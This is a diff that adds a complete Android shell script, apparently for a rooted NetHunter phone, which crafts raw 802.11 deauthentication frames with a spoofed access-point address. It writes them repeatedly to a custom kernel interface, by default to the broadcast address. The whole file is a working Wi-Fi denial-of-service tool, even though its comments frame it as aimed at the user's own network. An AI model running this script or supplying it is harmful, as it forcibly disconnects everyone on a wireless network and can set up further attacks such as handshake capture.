@@ -1,0 +1,42 @@
+#!/system/bin/sh
+# hp_deauth <dest-mac|ff:ff:ff:ff:ff:ff> <count> - deauth clients of YOUR associated AP.
+# Works ONLY in associated STA mode (monitor personality has no TX - firmware limit).
+# Source MAC = the AP we are associated to (a known peer), so the firmware radiates it.
+DEST="${1:-ff:ff:ff:ff:ff:ff}"; COUNT="${2:-5}"
+K=/data/local/nhsystem/kali-arm64
+[ "$COUNT" -gt 0 ] 2>/dev/null || COUNT=10
+[ "$COUNT" -gt 64 ] 2>/dev/null && COUNT=64
+# 1. leave monitor if we are in it (TX needs the STA personality)
+if [ "$(iw dev 2>/dev/null | grep -c Interface)" = "0" ]; then
+  [ -f /data/adb/hp_mon_watch.pid ] && kill "$(cat /data/adb/hp_mon_watch.pid 2>/dev/null)" 2>/dev/null
+  rm -f /data/adb/hp_mon_watch.pid
+  /data/adb/hp_mon_exit >/dev/null 2>&1
+fi
+# 2. associate to your own AP (via stored conf) if not already connected
+if ! iw dev wlan0 link 2>/dev/null | grep -qi "Connected to"; then
+  ip link set wlan0 up
+  chmod 644 "$K/root/wpa_nc.conf" 2>/dev/null
+  chroot "$K" /sbin/wpa_supplicant -B -i wlan0 -Dnl80211 -c /root/wpa_nc.conf >/dev/null 2>&1
+  chmod 600 "$K/root/wpa_nc.conf" 2>/dev/null
+  i=0; while [ "$i" -lt 20 ]; do
+    iw dev wlan0 link 2>/dev/null | grep -qi "Connected to" && break
+    sleep 1; i=$((i+1))
+  done
+fi
+BSSID=$(iw dev wlan0 link 2>/dev/null | grep -oiE "([0-9a-f]{2}:){5}[0-9a-f]{2}" | head -1)
+[ -z "$BSSID" ] && { echo "[hp] not associated - deauth needs a connection to your own AP"; exit 1; }
+# 3. build deauth frame: chan byte 0 (no-ROC, current channel) + 802.11 deauth, reason 7
+hexmac() { echo "$1" | tr 'A-F' 'a-f' | sed 's/^/\\x/; s/:/\\x/g'; }
+B=$(hexmac "$BSSID"); D=$(hexmac "$DEST")
+FRAME="\x00\xc0\x00\x00\x00${D}${B}${B}\x00\x00\x07\x00"
+# hp_shoot needs the whole frame in ONE write() (printf dribbles byte-by-byte and the
+# handler then sees count<25 -> EINVAL). Stage to a file, push with dd (single write).
+TMP=/data/local/tmp/hp_frame.bin
+printf "$FRAME" > "$TMP"
+# 4. fire COUNT single-shots, spaced ~1s (no ROC => safe to repeat)
+n=0; while [ "$n" -lt "$COUNT" ]; do
+  dd if="$TMP" of=/proc/hp_shoot bs=4096 2>/dev/null
+  n=$((n+1)); sleep 1
+done
+rm -f "$TMP"
+echo "[hp] sent $COUNT deauth frames: AP $BSSID -> $DEST"
